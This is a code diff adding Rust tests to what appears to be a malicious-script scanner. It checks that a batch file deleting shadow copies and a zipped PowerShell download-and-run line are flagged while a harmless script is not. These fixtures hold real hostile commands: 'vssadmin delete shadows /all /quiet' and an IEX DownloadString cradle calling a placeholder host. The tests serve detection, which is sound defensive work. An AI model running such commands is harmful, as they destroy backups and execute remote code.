@@ -382,3 +382,21 @@ fn rules_roundtrip_in_same_process() {
     assert!(ra.is_ok(), "{:?}", ra.err());
     assert!(rb.is_ok(), "{:?}", rb.err());
 }
+
+#[test]
+fn malicious_script_found_inside_zip() {
+    let d = tmp();
+    std::fs::write(d.join("run.bat"), b"@echo off\r\nvssadmin delete shadows /all /quiet\r\n").unwrap();
+    std::fs::write(d.join("pack.zip"), zip_bytes(&[("x.ps1", b"IEX (New-Object Net.WebClient).DownloadString('http://e/a')")])).unwrap();
+    std::fs::write(d.join("ok.ps1"), b"Get-ChildItem").unwrap();
+    assert_eq!(run(&d, &sigs(None), None, &HashSet::new()), [
+        t("threat", "Script: Deletes shadow copies (ransomware)", "run.bat"),
+        t("threat", "Script: Downloads and runs code", "pack.zip > x.ps1"),
+    ]);
+}
+
+#[test]
+fn known_folders_exist() {
+    let [dl, desk, startup] = sys::known_folders().unwrap();
+    assert!(dl.is_absolute() && desk.is_absolute() && startup.ends_with("Startup"), "{dl:?} {desk:?} {startup:?}");
+}
